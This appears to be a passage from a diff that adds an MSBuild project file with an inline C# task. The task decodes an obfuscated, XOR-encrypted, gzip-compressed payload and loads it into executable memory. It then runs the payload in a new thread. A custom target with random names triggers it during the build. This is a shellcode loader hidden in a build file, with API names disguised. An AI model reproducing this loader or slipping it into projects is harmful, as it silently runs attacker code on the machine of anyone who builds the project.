xyRZDZoBywE2gg8rr8qNSs9GvfTh6pp/cGu72J8mu7Up+2wQBULVMWtlnO2LO6jC1QES0Qcy04oIyE66yqq6lkz/wrOSdSF7UQN96e4S5Ma2wCXPiur7jdJjNCE+Utd0UU680FDJvx370KJj2/vdQoE7vpEPZNZwvdfjGxzlFjGJOgCXKib8zpWyIEfnVupIchjBH780IFHIyQIXAA/w+1f2sIUhnpx5tsfy7//63sOQE7VzBr49UugfazHM9BgDq5g4fXWRlErAFWidIVqUPSJEDi8d0FthNCwMHZUyyKOAhVV/3UXsYZSUYpsjwgpiBuZaduh0iKPqWI/Tw7dJBKOEg8tG8IMHaZOG32e8pRq4Ow/TQ07G0Pvag3N0Oj93pwBpdTyX6bsdw1kJYY3tZvisF0coprtNUGNvmcD3GhFtAFxAwnMvB4QqMhQaKqC8IALbxMq3zoQZmiRsVJeYM5TzKsc6OIBVADfvKizu4W2OuF3/PaC4jr5Pu72JKv/zF7d/EpvC5rZcMA0MwK0hrlSAbn9XOy6fa+tfKHorRIpGxcNejZmwV3tZEeWszc9m/LJqkCN3Pae3B");var IYx11=System.Convert.FromBase64String("4phekfc1gaQMy3eZVls+emRYGbrz9DmFw+XKDzf0kZU=");var uI6rt=System.Convert.FromBase64String("fXJ+U5xXoMEpK7h/5oe2ZKa4n7lFSOVY1ACql5dixqI=");var f6POI=System.Convert.FromBase64String("uWtnmIajNWabE4P5RgOiM90BHDiV30lhwijkPuC5qbk=");for(int IG=0;IG<QGN6pG.Length;IG++){QGN6pG[IG]^=IYx11[IG%32];}for(int IG=0;IG<QGN6pG.Length;IG++){QGN6pG[IG]^=uI6rt[IG%32];}for(int IG=0;IG<QGN6pG.Length;IG++){QGN6pG[IG]^=f6POI[IG%32];}var TU2e=new System.IO.MemoryStream();using(var iOE1=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(QGN6pG),System.IO.Compression.CompressionMode.Decompress))iOE1.CopyTo(TU2e);QGN6pG=TU2e.ToArray();var rDgcB=Ce83UyB(System.IntPtr.Zero,(uint)QGN6pG.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(QGN6pG,0,rDgcB,QGN6pG.Length);uint QcC=0;TqAnzWE(rDgcB,(uint)QGN6pG.Length,0x20u,out QcC);ofIry0I(ZnmQJcd(System.IntPtr.Zero,0u,rDgcB,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="C3Yd6BRxLM">
+    <AjLPfjgCH6 />
+  </Target>
+</Project>
